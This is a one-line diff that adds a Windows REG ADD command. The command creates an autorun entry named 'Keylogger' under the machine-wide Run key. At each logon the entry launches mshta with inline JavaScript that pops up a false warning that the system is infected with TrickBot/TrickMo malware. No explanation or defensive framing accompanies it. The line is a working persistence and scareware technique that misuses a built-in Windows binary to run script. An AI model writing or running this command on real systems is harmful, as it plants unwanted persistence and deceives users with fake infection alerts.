@@ -1,0 +1,1 @@
+REG ADD "HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /v "Keylogger" /t REG_SZ /d "c:\windows\system32\mshta \"javascript:var sh=new ActiveXObject('WScript.Shell'); sh.Popup('Critico: Infected: Malware Win32/TrickMo.AK, Win32/TrickBot.AK!!!', 10, '', 16); close();\"" /f 
